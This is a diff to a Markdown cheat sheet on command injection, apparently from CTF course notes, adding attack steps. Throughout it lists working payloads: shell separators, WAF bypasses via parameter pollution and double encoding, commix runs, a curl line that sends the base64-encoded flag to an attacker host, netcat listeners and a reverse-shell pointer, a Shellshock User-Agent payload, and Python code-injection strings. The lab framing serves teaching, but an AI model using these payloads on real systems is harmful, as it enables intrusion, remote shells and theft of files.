@@ -24,6 +24,9 @@ for p in '127.0.0.1;id' '127.0.0.1|id' '$(id)' '`id`' $'127.0.0.1\nid' '127.0.0.
 ```bash
 python scripts/injection/charfilter_probe.py "$T/ping" --data 'host=FUZZ'
 ```
+Standard tools: Burp Intruder on `host` with `wordlists/fuzz/special-chars.txt` (sort by status/length),
+or `commix -u "$T/ping" --data "host=127.0.0.1" -p host --batch` which tries the separators itself
+([filter-bypass](../05-injection/cmdi-filter-bypass.md), [commix](../tools/commix.md)).
 It sends `MARK<c>MARK` per char and says **passed / stripped / blocked**.
 
 | Result | Use (detail: [cmdi-filter-bypass](../05-injection/cmdi-filter-bypass.md)) |
@@ -40,6 +43,9 @@ It sends `MARK<c>MARK` per char and says **passed / stripped / blocked**.
 ## 3. A WAF answers "blocked" (CWE-184 / encoding)
 ```bash
 python scripts/injection/waf_variants.py $T/run cmd "ls;cat /flag/flag" --clean ls
+# curl only, the two classic bypasses:
+curl -s "$T/run?cmd=ls&cmd=ls%3b+cat+/flag/flag"      # HPP: WAF reads one copy, app the other
+curl -s "$T/run?cmd=ls%253b+cat+/flag/flag"           # double encoding
 ```
 | Works | Means → note |
 |---|---|
@@ -55,8 +61,8 @@ Note: [cmdi-waf-evasion](../05-injection/cmdi-waf-evasion.md)
 | `127.0.0.1;sleep 5` vs `;sleep 0` | 5 s difference | it runs → pick an output channel ↓ |
 | there's a log / history / report page | your line appears there | `x$(cat /flag/flag)` then read that page (inj7) |
 | web root writable | `;cat /flag/flag > /app/static/x.txt` → `GET /static/x.txt` | done |
-| egress to you (80/443) | `;curl http://YOU/$(base64 -w0 /flag/flag)` + `python scripts/xss/catch_server.py --port 80` | done |
-| nothing else | read char by char: `python scripts/injection/blind_cmd_time.py $T/ping --data 'host=127.0.0.1;{cmd}' --file /flag/flag` | slow but sure |
+| egress to you (80/443) | `;curl http://YOU/$(base64 -w0 /flag/flag)` + `python scripts/xss/catch_server.py --port 80` (or `python3 -m http.server 80` / `nc -lvnp 80`) | done |
+| nothing else | read char by char: `python scripts/injection/blind_cmd_time.py $T/ping --data 'host=127.0.0.1;{cmd}' --file /flag/flag`, or `commix -u $T/ping --data 'host=127.0.0.1' -p host --batch --technique=t --os-cmd 'cat /flag/flag'` | slow but sure |
 Note: [cmdi-blind-oob](../05-injection/cmdi-blind-oob.md)
 
 ## 5. Read the flag
@@ -68,7 +74,7 @@ Note: [cmdi-blind-oob](../05-injection/cmdi-blind-oob.md)
 | `flag{` | done |
 | `Permission denied` | [privesc-basics](../11-post-exploitation/privesc-basics.md) (`sudo -l`, SUID) |
 | not in `/flag` | [find-the-flag](../11-post-exploitation/find-the-flag.md), [04-where-is-the-flag](../00-start/04-where-is-the-flag.md) |
-| need a real shell | [reverse-shells](../11-post-exploitation/reverse-shells.md) (`python scripts/web/revshell.py IP 443`) |
+| need a real shell | [reverse-shells](../11-post-exploitation/reverse-shells.md) (`python scripts/web/revshell.py IP 443`, or pick one on revshells.com; listener `nc -lvnp 443`) |
 
 ## 6. No shell, but you control an **argument** (CWE-88)
 The tool is run as an argv list; your value is one argument.
@@ -88,5 +94,5 @@ Note: [argument-injection](../05-injection/argument-injection.md)
 | you **save** a setting (path, name, hostname), another button runs it ("ship", "run backup") | save `/tmp;id` → trigger → output on the trigger page (inj11) → [cmdi-second-order](../05-injection/cmdi-second-order.md) |
 | you **upload** a plugin/script, then "run tool X" | name your upload like a tool the runner calls (`tar`, `ls`) → PATH hijack (inj10) → [cmdi-path-hijack](../05-injection/cmdi-path-hijack.md) |
 | "exec into pod" / "deploy function" API | the command goes in `args`/body, the name is allow-listed (inj13) → [cmdi §exec APIs](../05-injection/cmdi.md#exec-apis--function-platforms) |
-| `/cgi-bin/*.sh` on old Apache | `-H 'User-Agent: () { :;}; echo; /bin/cat /flag/flag'` → [shellshock](../05-injection/shellshock.md) |
+| `/cgi-bin/*.sh` or `*.cgi`, "legacy / never decommissioned", live output but **no parameter** to inject into | `-H 'User-Agent: () { :;}; echo; /bin/cat /flag/flag'` (also `Referer`, `Cookie`); blind: `/bin/sleep 5` → [shellshock](../05-injection/shellshock.md) (midterm [mt6](../challenges/midterm-2026/mt6-legacy-diagnostics/README.md)) |
 | field goes into `eval`/`exec` of Python/PHP/JS (calculator, "expression", filter rule) | `__import__('os').popen('id').read()` / `system('id')` → [code-injection](../05-injection/code-injection.md) |
